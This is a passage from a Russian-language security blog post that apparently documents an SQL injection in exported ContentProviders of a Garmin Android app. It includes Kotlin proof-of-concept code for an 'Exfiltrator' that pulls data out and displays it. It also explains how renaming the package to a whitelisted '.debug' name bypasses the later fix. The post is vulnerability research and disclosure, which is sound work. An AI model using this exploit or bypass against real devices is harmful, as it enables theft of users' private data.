+</span></span><span class="line"><span class="cl">                <span class="n">sequenceIdx</span><span class="o">++</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="nc">Log</span><span class="p">.</span><span class="n">d</span><span class="p">(</span><span class="n">TAG</span><span class="p">,</span> <span class="s2">&#34;Exfiltrated data:</span><span class="se">\n</span><span class="si">${data.joinToString(separator = &#34;&#34;)}</span><span class="s2">&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">emit</span><span class="p">(</span><span class="k">data</span><span class="p">.</span><span class="n">joinToString</span><span class="p">(</span><span class="n">separator</span> <span class="p">=</span> <span class="s2">&#34;&#34;</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">private</span> <span class="k">suspend</span> <span class="k">fun</span> <span class="nf">query</span><span class="p">(</span><span class="n">uri</span><span class="p">:</span> <span class="n">Uri</span><span class="p">):</span> <span class="n">Boolean</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="n">withContext</span><span class="p">(</span><span class="nc">Dispatchers</span><span class="p">.</span><span class="n">IO</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="k">var</span> <span class="py">cursor</span><span class="p">:</span> <span class="n">Cursor</span><span class="p">?</span> <span class="p">=</span> <span class="k">null</span>
+</span></span><span class="line"><span class="cl">            <span class="k">try</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="n">cursor</span> <span class="p">=</span> <span class="n">context</span><span class="p">.</span><span class="n">contentResolver</span><span class="p">.</span><span class="n">query</span><span class="p">(</span><span class="n">uri</span><span class="p">,</span> <span class="k">null</span><span class="p">,</span> <span class="k">null</span><span class="p">,</span> <span class="k">null</span><span class="p">,</span> <span class="k">null</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">                <span class="k">if</span> <span class="p">(</span><span class="n">cursor</span> <span class="o">!=</span> <span class="k">null</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                    <span class="k">return</span><span class="nd">@withContext</span> <span class="n">cursor</span><span class="p">.</span><span class="n">count</span> <span class="p">&gt;</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                    <span class="k">return</span><span class="nd">@withContext</span> <span class="k">false</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span> <span class="k">catch</span> <span class="p">(</span><span class="n">e</span><span class="p">:</span> <span class="n">SecurityException</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="nc">Log</span><span class="p">.</span><span class="n">e</span><span class="p">(</span><span class="n">TAG</span><span class="p">,</span> <span class="s2">&#34;Permission denied accessing ContentProvider&#34;</span><span class="p">,</span> <span class="n">e</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span> <span class="k">catch</span> <span class="p">(</span><span class="n">e</span><span class="p">:</span> <span class="n">IllegalArgumentException</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="nc">Log</span><span class="p">.</span><span class="n">e</span><span class="p">(</span><span class="n">TAG</span><span class="p">,</span> <span class="s2">&#34;Invalid URI or ContentProvider not found&#34;</span><span class="p">,</span> <span class="n">e</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span> <span class="k">catch</span> <span class="p">(</span><span class="n">e</span><span class="p">:</span> <span class="n">Exception</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="nc">Log</span><span class="p">.</span><span class="n">e</span><span class="p">(</span><span class="n">TAG</span><span class="p">,</span> <span class="s2">&#34;Error querying ContentProvider&#34;</span><span class="p">,</span> <span class="n">e</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span> <span class="k">finally</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="n">cursor</span><span class="o">?.</span><span class="n">close</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">            <span class="k">false</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">companion</span> <span class="k">object</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">private</span> <span class="k">const</span> <span class="k">val</span> <span class="py">TAG</span> <span class="p">=</span> <span class="s2">&#34;Exfiltrator&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="k">private</span> <span class="k">const</span> <span class="k">val</span> <span class="py">OPTIMIZED</span><span class="n">_SEQUENCE</span> <span class="p">=</span> <span class="s2">&#34; {</span><span class="se">\&#34;</span><span class="s2">:,._-}[]0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></div><p>Чтобы не усложнять код эксплойта, решено было не реализовывать отдельную инъекцию для получения размера извлекаемых данных. Я просто взял размер который получился у меня и вставил его как константу <code>1544</code>.</p>
+<p>В ходе эксплуатации в логах видно какие запросы выполняются в БД мобильного приложения:
+
+  
+
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/db-logs.png" alt="/img/injection-for-an-athlete/db-logs.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/db-logs.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+
+Также сам эксплойт отдельно пишет логи:
+
+  
+
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/exploit-logs.png" alt="/img/injection-for-an-athlete/exploit-logs.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/exploit-logs.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+</p>
+<p>Для большей наглядности было решено выводить извлекаемые данные в интерфейс приложения-эксплойта.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">MainActivity</span> <span class="p">:</span> <span class="n">ComponentActivity</span><span class="p">()</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">override</span> <span class="k">fun</span> <span class="nf">onCreate</span><span class="p">(</span><span class="n">savedInstanceState</span><span class="p">:</span> <span class="n">Bundle</span><span class="p">?)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">super</span><span class="p">.</span><span class="n">onCreate</span><span class="p">(</span><span class="n">savedInstanceState</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">enableEdgeToEdge</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="n">setContent</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="n">GarminSQLiPoCTheme</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="n">Scaffold</span><span class="p">(</span><span class="n">modifier</span> <span class="p">=</span> <span class="nc">Modifier</span><span class="p">.</span><span class="n">fillMaxSize</span><span class="p">())</span> <span class="p">{</span> <span class="n">innerPadding</span> <span class="o">-&gt;</span>
+</span></span><span class="line"><span class="cl">                    <span class="n">ExfiltratedData</span><span class="p">(</span><span class="n">modifier</span> <span class="p">=</span> <span class="nc">Modifier</span><span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="n">innerPadding</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nd">@SuppressLint</span><span class="p">(</span><span class="s2">&#34;CoroutineCreationDuringComposition&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="nd">@Composable</span>
+</span></span><span class="line"><span class="cl"><span class="k">fun</span> <span class="nf">ExfiltratedData</span><span class="p">(</span><span class="n">modifier</span><span class="p">:</span> <span class="n">Modifier</span> <span class="p">=</span> <span class="n">Modifier</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">val</span> <span class="py">context</span> <span class="p">=</span> <span class="nc">LocalContext</span><span class="p">.</span><span class="n">current</span>
+</span></span><span class="line"><span class="cl">    <span class="k">val</span> <span class="py">exfiltrator</span> <span class="p">=</span> <span class="n">remember</span> <span class="p">{</span> <span class="n">Exfiltrator</span><span class="p">(</span><span class="n">context</span><span class="p">)</span> <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="k">var</span> <span class="py">extractedData</span> <span class="k">by</span> <span class="n">remember</span> <span class="p">{</span> <span class="n">mutableStateOf</span><span class="p">(</span><span class="s2">&#34;&#34;</span><span class="p">)</span> <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="n">LaunchedEffect</span><span class="p">(</span><span class="n">exfiltrator</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="n">exfiltrator</span><span class="p">.</span><span class="n">startAttack</span><span class="p">().</span><span class="n">collect</span> <span class="p">{</span> <span class="k">data</span> <span class="o">-&gt;</span>
+</span></span><span class="line"><span class="cl">            <span class="n">extractedData</span> <span class="p">=</span> <span class="k">data</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">val</span> <span class="py">scrollState</span> <span class="p">=</span> <span class="n">rememberScrollState</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="n">Column</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">        <span class="n">modifier</span> <span class="p">=</span> <span class="n">modifier</span>
+</span></span><span class="line"><span class="cl">            <span class="p">.</span><span class="n">verticalScroll</span><span class="p">(</span><span class="n">scrollState</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="mi">16</span><span class="p">.</span><span class="n">dp</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="n">Text</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">            <span class="n">text</span> <span class="p">=</span> <span class="s2">&#34;Hello Garmin!</span><span class="se">\n\n</span><span class="si">$extractedData</span><span class="s2">&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">            <span class="n">modifier</span> <span class="p">=</span> <span class="nc">Modifier</span><span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="mi">8</span><span class="p">.</span><span class="n">dp</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></div>
+  
+
+<div class="box fancy-figure caption-position-bottom" style="max-width:40%">
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/app-data.png" alt="/img/injection-for-an-athlete/app-data.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/app-data.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+
+<h2 id="но-это-был-еще-не-конец">Но это был еще не конец&hellip;</h2>
+<p>Подготовив все необходимое для отчета, я неожиданно понял, что версия приложения которую я скачал для исследований была не самая новая. Более того, она отличалась на целую маржорную часть&hellip; Все описанные выше действия проводились на версии <code>4.73.3</code>, а на момент подготовки отчета актуальной была <code>5.14</code>. Будучи готовым к самому худшему я поставил самую новую версию и проверил на ней эксплойт. Он конечно же не сработал. Но сдаваться это не мой стиль и закинув новую версию в декомпилятор я начал изучать что же там исправили.</p>
+<p>Во-первых, они убрали бесполезный флаг <code>android:protectionLevel</code> из провайдера, но сами провайдеры остались экспортированными. Что оставляло определенную надежду на успешную эксплуатацию или поиск новых уязвимостей. Во-вторых, в оба уязвимых провайдера они добавили проверку на имя пакета взывающего приложения и его соответствия белому списку:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-java" data-lang="java"><span class="line"><span class="cl"><span class="kd">public</span><span class="w"> </span><span class="kd">static</span><span class="w"> </span><span class="kt">boolean</span><span class="w"> </span><span class="nf">m18185a</span><span class="p">(</span><span class="n">String</span><span class="w"> </span><span class="n">str</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">C21868k</span><span class="p">.</span><span class="na">m28483j</span><span class="p">().</span><span class="na">getClass</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">JSONArray</span><span class="w"> </span><span class="n">jSONArray</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">JSONArray</span><span class="p">(</span><span class="n">C9048i</span><span class="p">.</span><span class="na">f39804c</span><span class="p">.</span><span class="na">m11180a</span><span class="p">().</span><span class="na">f39823b</span><span class="p">.</span><span class="na">mo11170h</span><span class="p">(</span><span class="s">&#34;content_provider_consuming_apps_whitelist&#34;</span><span class="p">));</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">length</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">jSONArray</span><span class="p">.</span><span class="na">length</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i10</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">0</span><span class="p">;</span><span class="w"> </span><span class="n">i10</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">length</span><span class="p">;</span><span class="w"> </span><span class="n">i10</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">C36065r</span><span class="p">.</span><span class="na">m52958g</span><span class="p">(</span><span class="n">str</span><span class="p">,</span><span class="w"> </span><span class="n">jSONArray</span><span class="p">.</span><span class="na">getString</span><span class="p">(</span><span class="n">i10</span><span class="p">)))</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="kc">true</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="kc">false</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="n">String</span><span class="w"> </span><span class="n">callingPackage</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">getCallingPackage</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="n">c15128a</span><span class="p">.</span><span class="na">getClass</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">C15128a</span><span class="p">.</span><span class="na">m18185a</span><span class="p">(</span><span class="n">callingPackage</span><span class="p">)</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="n">TextUtils</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">(</span><span class="n">str</span><span class="p">))</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	</span><span class="c1">// Do dangerous things</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
+</span></span></span></code></pre></div><p>Никаких других проверок не было и фактически, для обхода этой проверки мне было достаточно поменять имя пакета своего эксплойта на любое из имен имеющихся в белом списке. На момент исследования он выглядел вот так:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">[&#34;com.garmin.android.apps.connectmobile&#34;,&#34;com.garmin.android.apps.dive&#34;,&#34;com.garmin.android.apps.explore&#34;,&#34;com.garmin.android.apps.explore.develop&#34;,&#34;com.garmin.android.apps.golf&#34;,&#34;com.garmin.android.apps.messenger&#34;,&#34;com.garmin.android.apps.virb&#34;,&#34;com.garmin.android.apps.vivokid&#34;,&#34;com.garmin.android.driveapp.dezl&#34;,&#34;com.garmin.android.marine&#34;,&#34;com.garmin.connectiq&#34;,&#34;tacx.android&#34;,&#34;com.garmin.android.apps.gccm&#34;,&#34;com.garmin.android.apps.shotview&#34;,&#34;com.garmin.android.apps.shotview.debug&#34;,&#34;com.garmin.android.apps.shotview.release&#34;]
+</span></span></code></pre></div><p>Помимо вполне валидных имен пакетов, которые точно есть в Google Play, я нашел пару приложений с суффиксом <code>.debug</code>, что явно указывало на отладочные версии приложений, которые точно никуда не выкладываются кроме внутреннего контура компании. А значит злоумышленники вполне могли бы использовать такое имя и даже выложить такое приложение в маркет. Для теста я поменял имя пакета эксплойта на <code>com.garmin.android.apps.shotview.debug</code> и это отлично сработало. В приложении опять начали отображаться данные полученные с помощью инъекции, а значит основная уязвимость исправлена не была и работа не пропала даром.</p>
+          
+          
+
+
+        
+        
+
+        
+            <hr/>
+            <section id="social-share">
+              <div class="footer-links">
+                
+
+<div class="share-box" role="region">
+    <ul class="share" aria-label="Social sharing" role="list">
+      
+      <li role="listitem">
+        <a href="//twitter.com/share?url=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f&amp;text=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0&amp;via=" target="_blank" rel="noopener noreferrer" title="Share on Twitter">
+          <i class="fab fa-twitter" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Twitter</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="//www.facebook.com/sharer/sharer.php?u=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f" target="_blank" rel="noopener noreferrer" title="Share on Facebook">
+          <i class="fab fa-facebook" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Facebook</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="//reddit.com/submit?url=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on Reddit">
+          <i class="fab fa-reddit" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Reddit</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="//www.linkedin.com/shareArticle?url=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on LinkedIn">
+          <i class="fab fa-linkedin" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on LinkedIn</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="//www.stumbleupon.com/submit?url=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on StumbleUpon">
+          <i class="fab fa-stumbleupon" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on StumbleUpon</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="//www.pinterest.com/pin/create/button/?url=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f&amp;description=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on Pinterest">
+          <i class="fab fa-pinterest" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Pinterest</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="mailto:?body=http%3a%2f%2flocalhost%3a1313%2fru%2fposts%2finjection-for-an-athlete%2f&amp;subject=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" title="Share via email">
+          <i class="fab fa-at" aria-hidden="true"></i>
+          <span class="visually-hidden">Share via email</span>
+        </a>
+      </li>
+    </ul>
+  </div>
+  
+
+              </div>
+            </section>
+        
+
+        
+        
+      </article>
+
+      
+        
+          <a href="http://localhost:1313/ru/posts/frida17-migration/" class="nav-side-arrow nav-side-prev" title="Миграция на Frida 17" aria-label="Предыдущий: Миграция на Frida 17">
+            <i class="fas fa-chevron-left"></i>
+          </a>
+        
+        
+        <ul class="post-pager blog-post-pager">
+          
+            <li class="pager-prev">
+              <a href="http://localhost:1313/ru/posts/frida17-migration/" data-bs-toggle="tooltip" data-bs-placement="top" title="Миграция на Frida 17"><i class="fas fa-chevron-left"></i> Предыдущий</a>
+            </li>
+          
+          <li class="pager-center">
+            
+
+          </li>
+          
+            <li class="pager-next"></li>
+          
+        </ul>
+      
+
+
+      
+
+      <div class="toc-wrapper" id="toc-wrapper" data-toc-mode="headings">
+  <div class="toc-panel" id="toc-panel" role="dialog" aria-label="Table of contents">
+    <div class="toc-header">
+      <span class="toc-title">Table of Contents</span>
+      <button class="toc-close" id="toc-close" aria-label="Close table of contents">&times;</button>
+    </div>
+    <nav class="toc-body"><nav id="TableOfContents">
+  <ul>
+    <li><a href="#ssoprovider">SSOProvider</a></li>
+    <li><a href="#devicesprovider">DevicesProvider</a></li>
+    <li><a href="#эксплуатация-уязвимости">Эксплуатация уязвимости</a></li>
+    <li><a href="#но-это-был-еще-не-конец">Но это был еще не конец&hellip;</a></li>
+  </ul>
+</nav></nav>
+  </div>
+  <div class="toc-backdrop" id="toc-backdrop"></div>
+</div>
+
+    </div>
+  </div>
+</div>
+
+    
+      
+<footer>
+  <div class="container">
+    
+    <div class="row">
+      <div class="col-md-10 offset-md-1">
+        <ul class="list-inline text-center footer-links">
+          
+          
+          
+              <li class="list-inline-item" >
+		  <a rel="noopener noreferrer" href="https://github.com/Fi5t" title="GitHub" aria-label="GitHub">
+		
+                  <span class="fa-stack fa-lg">
+                    <i class="fas fa-circle fa-stack-2x"></i>
+                    <i class="fab fa-github fa-stack-1x fa-inverse" aria-hidden="true"></i>
+                  </span>
+                </a>
+              </li>
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+              <li class="list-inline-item" >
+		  <a rel="noopener noreferrer" href="https://www.youtube.com/c/AndroidGuards" title="Youtube" aria-label="Youtube">
+		
+                  <span class="fa-stack fa-lg">
+                    <i class="fas fa-circle fa-stack-2x"></i>
+                    <i class="fab fa-youtube fa-stack-1x fa-inverse" aria-hidden="true"></i>
+                  </span>
+                </a>
+              </li>
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          <li class="list-inline-item">
+            <a href="/ru/index.xml" title="RSS">
+              <span class="fa-stack fa-lg">
+                <i class="fas fa-circle fa-stack-2x"></i>
+                <i class="fas fa-rss fa-stack-1x fa-inverse"></i>
+              </span>
+            </a>
+          </li>
+          
+          
+        </ul>
+        <p class="credits copyright text-muted">
+          
+            
+              Fi5t
+            
+            &nbsp;&bull;&nbsp;
+          
+          &copy;
+          
+            2025
+          
+
+          
+            &nbsp;&bull;&nbsp;
+          
+          
+            <a href="http://localhost:1313/ru/">(не)Уникальный опыт</a>
+          
+        </p>
+        
+        <p class="credits theme-by text-muted">
+          На базе <a href="https://gohugo.io">Hugo v0.162.1</a> &nbsp;&bull;&nbsp; Тема <a href="https://github.com/halogenica/beautifulhugo">Beautiful Hugo</a> на базе <a href="https://deanattali.com/beautiful-jekyll/">Beautiful Jekyll</a>
+          
+        </p>
+      </div>
+    </div>
+  </div>
+</footer>
+
+      
+
+      
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.45/dist/katex.min.js" integrity="sha384-Tt7wBxLKwSzFVRET4O4U9H6v8MNaQ/CjN2FMP4xFm0ErrFu6aNqoonRVW5W40iGI" crossorigin="anonymous"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.45/dist/contrib/auto-render.min.js" integrity="sha384-bjyGPfbij8/NDKJhSGZNP/khQVgtHUE5exjm4Ydllo42FwIgYsdLO2lXGmRBf5Mz" crossorigin="anonymous" onload="renderMathInElement(document.body);"></script>
+<script src="https://code.jquery.com/jquery-4.0.0.slim.min.js" integrity="sha384-tcspKDb5tWvyRCOWzevlAeQgHeEzYdUHJpcgnIhcP9w4CnfD7DLAcS+k9QzLbRJO" crossorigin="anonymous"></script>
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.8/dist/js/bootstrap.bundle.min.js" integrity="sha384-FKyoEForCGlyvwx9Hj09JcYn3nv7wiPVlz7YYwJrWVcXK/BmnVDxM+D2scQbITxI" crossorigin="anonymous"></script>
+
+<script src="/js/main.js"></script><script src="/js/toc.js"></script><script src="https://cdn.jsdelivr.net/npm/photoswipe@5.4.4/dist/umd/photoswipe.umd.min.js" integrity="sha384-k8EKyYcONphQ7zH4cQ0888JapXwrLTXQl/Ue1/jYgjVYahln1NWpnt2S4IC56LNh" crossorigin="anonymous"></script>
+<script src="https://cdn.jsdelivr.net/npm/photoswipe@5.4.4/dist/umd/photoswipe-lightbox.umd.min.js" integrity="sha384-IiBVbUz6+U+Tbm/ijO2P0XRwcVzNfrMzloNLkrqHkbi6w5H0v6ie4fI9BIO4SwdK" crossorigin="anonymous"></script><script src="/js/load-photoswipe.js"></script>
+
+
+
+
+
+
+
+
+
+
+
+
+
+    
+  </body>
+</html>
